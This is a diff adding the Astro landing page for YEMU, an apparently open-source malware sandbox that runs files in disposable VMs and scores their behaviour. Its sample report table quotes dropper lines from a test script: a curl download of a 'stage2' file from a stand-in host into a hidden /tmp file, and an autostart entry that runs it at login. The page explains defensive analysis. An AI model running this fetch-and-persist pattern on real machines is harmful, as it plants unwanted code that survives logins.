@@ -1,0 +1,414 @@
+---
+import { getImage } from 'astro:assets';
+import report from '../assets/shots/report.png';
+import reportPhone from '../assets/shots/report-phone.png';
+import Emu from '../components/Emu.astro';
+import InstallTabs from '../components/InstallTabs.astro';
+import SiteLayout from '../layouts/SiteLayout.astro';
+import { release, REPO_URL } from '../lib/yemu';
+
+// phones get the verdict and its reasons, cut out of the same screenshot: the whole window can't be read there
+const wide = await getImage({ src: report, format: 'webp', widths: [960, 1120, 1680, 2240] });
+const phone = await getImage({ src: reportPhone, format: 'webp', widths: [465, 700, 930] });
+
+const SAMPLE_URL = `${REPO_URL}/blob/main/tests/e2e/dropper.sh`;
+
+// A real run of tests/e2e/dropper.sh on an Ubuntu guest with the default settings, 15 December 2026.
+// The points are the defaults in yemu/config.py, and they are the whole sum: 5 + 15 + 20 + 45 + 1 = 86.
+const run = [
+  {
+    code: 'curl -s -m 5 http://update.example-cdn.net/stage2 -o /tmp/.stage2',
+    seen: [
+      ['It ran curl, a tool that droppers like.', 5],
+      ['It connected to a public address. YEMU’s fake internet answered, so nothing left the VM.', 15],
+    ],
+  },
+  {
+    code: "printf '…Exec=/tmp/.stage2' > ~/.config/autostart/updater.desktop",
+    seen: [['It wrote to a folder whose contents start at every login.', 20]],
+  },
+  {
+    code: 'Both lines together',
+    plain: true,
+    seen: [['It downloaded a file, then set up autostart. Ordinary software rarely does that.', 45]],
+  },
+  {
+    code: 'The file itself',
+    plain: true,
+    seen: [['It matches YEMU’s own dropper rule, a loose one that counts for little.', 1]],
+  },
+] as { code: string; plain?: boolean; seen: [string, number][] }[];
+const total = run.flatMap(({ seen }) => seen).reduce((sum, [, points]) => sum + points, 0);
+
+const records = [
+  ['Programs, files', 'eBPF, or strace where eBPF can’t run', 'Process Monitor and Sysmon, registry included'],
+  ['Network', 'A fake internet answers DNS, HTTP and TLS, and logs every request', 'The same'],
+  ['Disk', 'Every file that was created, changed or deleted, with dropped programs copied out', 'The same'],
+  ['Memory', 'Volatility 3 reads the guest’s RAM, and YARA scans the sample’s processes', 'The same'],
+  ['Screen', 'A screenshot every 5 seconds', 'The same'],
+];
+---
+
+<SiteLayout
+  title="YEMU: run suspicious files in a throwaway VM"
+  description="YEMU runs a file in a disposable virtual machine on your own PC, records what it does and scores it from 0 to 100. Free and open source, for Windows and Linux."
+>
+  <div class="hero">
+    <div class="wrap">
+      <div class="pitch">
+        <h1>Run suspicious files in a throwaway VM.</h1>
+        <p>YEMU records what they do on your own PC, then scores them and shows why.</p>
+        <p class="actions">
+          <a class="button" href="/download/">Download{release && ` YEMU ${release.version}`}</a>
+          <span>Free and open source, for Windows and Linux</span>
+        </p>
+      </div>
+      <div class="emu"><Emu /></div>
+      <picture>
+        <source
+          media="(max-width: 760px)"
+          srcset={phone.srcSet.attribute}
+          sizes="calc(100vw - 40px)"
+          width={reportPhone.width}
+          height={reportPhone.height}
+        />
+        <img
+          class="shot"
+          src={wide.src}
+          srcset={wide.srcSet.attribute}
+          sizes="(min-width: 1168px) 1120px, calc(100vw - 48px)"
+          width={report.width}
+          height={report.height}
+          fetchpriority="high"
+          alt="YEMU’s report for dropper.sh: 86 out of 100, malicious, with the reasons for the verdict"
+        />
+      </picture>
+    </div>
+  </div>
+
+  <section id="run" class="section">
+    <div class="wrap">
+      <h2>That report, line by line</h2>
+      <p class="text">
+        <a href={SAMPLE_URL}>dropper.sh</a> is a harmless test script in YEMU’s repo that acts like a dropper, the
+        small program that brings in the real malware. These are the lines that matter and what YEMU made of them.
+      </p>
+      <table class="run">
+        <thead>
+          <tr><th scope="col">In the script</th><th scope="col">What YEMU saw</th><th scope="col">Points</th></tr>
+        </thead>
+        <tbody>
+          {
+            run.map(({ code, plain, seen }) =>
+              seen.map(([text, points], index) => (
+                <tr class:list={{ first: index === 0 }}>
+                  {index === 0 && (
+                    <th scope="row" rowspan={seen.length}>
+                      {plain ? code : <code>{code}</code>}
+                    </th>
+                  )}
+                  <td>{text}</td>
+                  <td class="points">{points}</td>
+                </tr>
+              )),
+            )
+          }
+        </tbody>
+        <tfoot>
+          <tr>
+            <th scope="row" colspan="2">Malicious, because it’s 70 or more</th>
+            <td class="points">{total}</td>
+          </tr>
+        </tfoot>
+      </table>
+      <p class="text">
+        Every report explains itself this way, and you can change any of the points.
+        <a href="/docs/scoring/">How scoring works</a>
+      </p>
+    </div>
+  </section>
+
+  <section id="danger" class="danger section">
+    <div class="wrap">
+      <h2>This runs real malware</h2>
+      <div class="columns">
+        <p>
+          The VM goes back to a clean snapshot before every run. Its network can’t reach yours, and if YEMU finds that
+          it could, the run stops before the sample starts. Nothing you analyze is uploaded.
+        </p>
+        <p>
+          That lowers the risk, but malware can still escape a VM, and some of it notices one and behaves. Use a PC
+          you’re willing to lose, and read the <a href="/security/#threat-model">threat model</a> first. YEMU is still
+          in development and isn’t hardened for production use.
+        </p>
+      </div>
+    </div>
+  </section>
+
+  <section id="records" class="section">
+    <div class="wrap">
+      <h2>What it records</h2>
+      <table class="records">
+        <thead>
+          <tr><td></td><th scope="col">In a Linux VM</th><th scope="col">In a Windows 11 VM</th></tr>
+        </thead>
+        <tbody>
+          {
+            records.map(([what, linux, windows]) => (
+              <tr>
+                <th scope="row">{what}</th>
+                <td data-vm="Linux">{linux}</td>
+                <td data-vm="Windows 11">{windows}</td>
+              </tr>
+            ))
+          }
+        </tbody>
+      </table>
+      <p class="text">
+        On your side, capa lists what the code is able to do, and Sigma and abuse.ch lists are checked against what it
+        did. <a href="/docs/what-a-run-records/">Everything in a report</a>
+      </p>
+    </div>
+  </section>
+
+  <section id="install" class="section install">
+    <div class="wrap">
+      <div>
+        <h2>Set it up</h2>
+        <p class="text">
+          You need QEMU and a CPU with virtualization turned on. <code>yemu doctor</code> tells you what’s missing, and
+          <code>yemu vm create</code> builds the VM for you.
+        </p>
+        <p class="text"><a href="/docs/install/">Install guide</a></p>
+      </div>
+      <InstallTabs />
+    </div>
+  </section>
+</SiteLayout>
+
+<style>
+  .hero {
+    /* amber down to the middle of the screenshot */
+    background: linear-gradient(var(--amber) calc(100% - 240px), var(--bg) calc(100% - 240px));
+    color: var(--ink);
+    padding: 40px 24px 0;
+  }
+  .hero .wrap {
+    display: grid;
+    grid-template-columns: minmax(0, 1fr) clamp(220px, 30vw, 360px);
+    column-gap: 40px;
+  }
+  .pitch {
+    align-self: center;
+    padding-block: 24px 64px;
+  }
+  .pitch h1 {
+    max-width: 12em;
+  }
+  .pitch > p {
+    max-width: 30em;
+    margin-top: 20px;
+    font-size: 22px;
+    line-height: 1.4;
+  }
+  .pitch > .actions {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: 12px 20px;
+    max-width: none;
+    margin-top: 32px;
+    font-size: 17px;
+  }
+  .hero .button {
+    background: var(--ink);
+    color: var(--paper);
+  }
+  .emu {
+    align-self: end;
+    margin-inline-end: 24px;
+  }
+  .emu :global(svg) {
+    display: block;
+    width: 100%;
+  }
+  .hero picture {
+    grid-column: 1 / -1;
+  }
+  .shot {
+    display: block;
+    width: 100%;
+  }
+
+  .text {
+    max-width: 38em;
+    margin-top: 16px;
+  }
+
+  .run {
+    margin-top: 36px;
+  }
+  .run :is(th, td) {
+    padding: 16px 24px 16px 0;
+    text-align: start;
+    vertical-align: top;
+    font-weight: 400;
+  }
+  .run thead th {
+    padding-block: 0 12px;
+    color: var(--muted);
+    font-size: 16px;
+  }
+  .run tbody .first > * {
+    border-top: 1px solid var(--border);
+  }
+  .run tbody th {
+    width: 44%;
+  }
+  .run code {
+    font-size: 15px;
+    line-height: 1.6;
+    overflow-wrap: anywhere;
+  }
+  .run .points,
+  .run thead th:last-child {
+    padding-inline-end: 0;
+    text-align: end;
+    font-variant-numeric: tabular-nums;
+  }
+  .run .points {
+    font-size: 22px;
+    font-weight: 700;
+    line-height: 1.2;
+  }
+  .run tfoot :is(th, td) {
+    border-top: 4px solid var(--text);
+    font-size: 22px;
+    font-weight: 700;
+  }
+  .run tfoot th {
+    padding-top: 20px;
+  }
+  .run tfoot .points {
+    font-size: 64px;
+    font-weight: 800;
+    line-height: 1;
+    letter-spacing: -0.03em;
+  }
+
+  .danger {
+    background: var(--amber);
+    color: var(--ink);
+  }
+  .danger h2 {
+    font-size: clamp(38px, 5.6vw, 68px);
+    line-height: 1.02;
+  }
+  .danger a {
+    text-decoration-color: currentColor;
+  }
+  .columns {
+    display: grid;
+    grid-template-columns: repeat(2, minmax(0, 1fr));
+    gap: 20px 56px;
+    margin-top: 28px;
+    font-size: 20px;
+  }
+
+  .records {
+    margin-top: 32px;
+  }
+  .records :is(th, td) {
+    padding: 16px 32px 16px 0;
+    text-align: start;
+    vertical-align: top;
+  }
+  .records thead th {
+    padding-block: 0 12px;
+  }
+  .records tbody tr {
+    border-top: 1px solid var(--border);
+  }
+  .records tbody th {
+    width: 20%;
+  }
+  .records tbody td {
+    width: 40%;
+  }
+
+  .install {
+    background: var(--surface);
+  }
+  .install .wrap {
+    display: grid;
+    grid-template-columns: minmax(0, 5fr) minmax(0, 8fr);
+    gap: 32px 56px;
+    align-items: start;
+  }
+
+  @media (max-width: 760px) {
+    .hero {
+      padding: 20px 20px 0;
+      background: linear-gradient(var(--amber) calc(100% - 100px), var(--bg) calc(100% - 100px));
+    }
+    .hero .wrap {
+      display: block;
+    }
+    .pitch {
+      padding-bottom: 8px;
+    }
+    .pitch > p {
+      font-size: 19px;
+    }
+    .emu {
+      width: 170px;
+      margin-inline: auto 8px;
+    }
+    .columns,
+    .install .wrap {
+      grid-template-columns: minmax(0, 1fr);
+    }
+    .run thead {
+      position: absolute;
+      clip-path: inset(50%);
+    }
+    .run :is(tbody, tfoot) tr {
+      display: grid;
+      grid-template-columns: minmax(0, 1fr) auto;
+    }
+    .run tbody th {
+      grid-column: 1 / -1;
+      width: auto;
+      padding-bottom: 0;
+      font-weight: 700;
+    }
+    .run tbody .first > td {
+      border-top: 0;
+    }
+    .run tbody td {
+      padding-block: 8px 12px;
+    }
+    .records,
+    .records tbody,
+    .records tr,
+    .records :is(th, td) {
+      display: block;
+      width: auto;
+    }
+    .records thead {
+      position: absolute;
+      clip-path: inset(50%);
+    }
+    .records tbody tr {
+      padding-block: 16px;
+    }
+    .records tbody :is(th, td) {
+      width: auto;
+      padding: 2px 0;
+    }
+    .records td[data-vm]::before {
+      content: attr(data-vm) ': ';
+      color: var(--muted);
+    }
+  }
+</style>
